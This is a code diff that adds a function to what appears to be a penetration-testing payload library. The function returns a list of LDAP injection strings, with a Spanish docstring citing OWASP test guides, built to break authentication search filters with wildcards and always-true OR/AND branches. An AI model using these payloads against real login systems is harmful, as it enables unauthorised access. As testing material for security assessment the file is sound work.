@@ -824,6 +824,39 @@ def load_nosql_operator_payloads(field: str = "password") -> List[dict]:
 
 
 # ---------------------------------------------------------------------------
+# 8b. LDAP injection payloads
+# ---------------------------------------------------------------------------
+
+def load_ldap_injection_payloads(field: str = "username") -> List[str]:
+    """Genera payloads clasicos de LDAP injection para romper filtros de busqueda.
+
+    `field` se acepta por consistencia de firma con las demas load_*_payloads
+    (y para dejar la puerta abierta a variantes dependientes del nombre del
+    atributo LDAP, p.ej. cn/uid/mail), pero los payloads en si son genericos:
+    cierran un filtro LDAP tipico `(&(ATTR=INPUT)(password=PASS))` con `)` y
+    `(` balanceados e inyectan una rama `|` (OR) o `&` (AND) siempre verdadera,
+    o usan el wildcard `*` para matchear cualquier valor del atributo.
+
+    No requiere conocer el filtro LDAP exacto de la app objetivo: estos
+    patrones son los documentados en OWASP WSTG-ATHN-06 / WSTG-INPV-06 para
+    LDAP injection sobre formularios de autenticacion.
+    """
+    _ = field  # reservado para variantes futuras dependientes del atributo
+    return [
+        "*",
+        "*)(uid=*))(|(uid=*",
+        "*)(cn=*))(|(cn=*",
+        "admin)(&)",
+        "admin)(|(password=*)",
+        "*)(|(objectClass=*",
+        "*)(&(password=*)(|(uid=*",
+        "*))%00",
+        ")(cn=*",
+        "*)(mail=*))(|(mail=*",
+    ]
+
+
+# ---------------------------------------------------------------------------
 # 9. JWT tampering payloads
 # ---------------------------------------------------------------------------
 
